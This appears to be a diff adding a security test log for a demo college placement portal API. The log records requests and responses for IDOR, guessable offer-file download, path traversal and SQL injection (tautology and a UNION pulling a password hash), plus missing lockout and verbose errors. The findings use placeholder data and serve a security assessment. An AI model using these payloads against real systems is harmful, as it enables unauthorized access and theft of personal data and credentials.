@@ -1,0 +1,53 @@
+
+### V1a student creates job
+> POST /api/jobs (as stud1)
+< HTTP 201  {"id":3,"title":"Fake Job","company":"Evil Inc"}
+
+### V1b IDOR: stud2 reads stud1 eligibility
+> GET /api/students/1/jobs/1/eligibility (as stud2)
+< HTTP 200  {"student":{"id":1,"roll_no":"01FE22BCS001","name":"Aarav Kulkarni","email":"aarav@example.test","phone":"9000000001","dob":"2004-03-14","address":"12 Demo Street, Hubballi","branch":"CSE","cgpa":8.7,"backlogs":0},"job":{"id":1,"title":"Backend Engineer","comp ...[truncated]
+
+### V3a own eligibility response
+> GET /api/students/1/jobs/1/eligibility (as stud1)
+< HTTP 200  {"student":{"id":1,"roll_no":"01FE22BCS001","name":"Aarav Kulkarni","email":"aarav@example.test","phone":"9000000001","dob":"2004-03-14","address":"12 Demo Street, Hubballi","branch":"CSE","cgpa":8.7,"backlogs":0},"job":{"id":1,"title":"Backend Engineer","comp ...[truncated]
+
+### V3b search response
+> GET /api/students/search?branch=ECE (as tpo1)
+< HTTP 200  [{"id":2,"roll_no":"01FE22BEC002","name":"Diya Patil","email":"diya@example.test","phone":"9000000002","dob":"2004-07-02","address":"34 Sample Road, Dharwad","branch":"ECE","cgpa":7.1,"backlogs":1}]
+
+(offer issued to student 1 -> filename returned: offer_1_1.txt)
+
+### V4a stud2 downloads stud1 offer by guessing name
+> GET /api/offers/files/offer_1_1.txt (as stud2)
+< HTTP 200  OFFER LETTER
+
+Candidate: Aarav Kulkarni (01FE22BCS001)
+Position: Backend Engineer
+Company: Acme Corp
+
+
+### V4b path traversal
+> GET /api/offers/files/..%2Fsecret.txt (as stud1)
+< HTTP 200  TOP-SECRET-OUTSIDE-OFFER-DIR
+
+### V5a SQLi tautology
+> GET /api/students/search?branch=' OR '1'='1 (as tpo1)
+< HTTP 200  [{"id":1,"roll_no":"01FE22BCS001","name":"Aarav Kulkarni","email":"aarav@example.test","phone":"9000000001","dob":"2004-03-14","address":"12 Demo Street, Hubballi","branch":"CSE","cgpa":8.7,"backlogs":0},{"id":2,"roll_no":"01FE22BEC002","name":"Diya Patil","em ...[truncated]
+
+### V5b SQLi UNION (users table)
+> GET /api/students/search?branch=x' UNION SELECT ... FROM users-- (as tpo1)
+< HTTP 200  [{"id":1,"roll_no":"tpo1","name":"d425f45a6657de867763668323db9eb5:89f4ec5fecde4ec4a3da97818a45d8fd467bee82039bc6d540cc9672a09f753c1f45469cd9b38a2e754106056a0f527d6fca1c7a870205d6410d36142592caa0","email":"tpo","phone":null,"dob":null,"address":null,"branch":n ...[truncated]
+
+### O1 malformed input
+> GET /api/students/search?branch=' (as tpo1)
+< HTTP 500  {"error":"unrecognized token: \"'''\""}
+
+### O2 response headers on GET /api/jobs
+< connection: keep-alive | content-type: application/json | date: Fri, 11 Dec 2026 08:23:57 GMT | keep-alive: timeout=5 | transfer-encoding: chunked
+
+### O3 oversized body (300 KB)
+> POST /api/jobs raw 300KB (as tpo1)
+< HTTP 400  {"error":"title, company, minCgpa, maxBacklogs, branches are required"}
+
+### O4 10 consecutive wrong passwords for stud3
+< statuses: 401,401,401,401,401,401,401,401,401,401
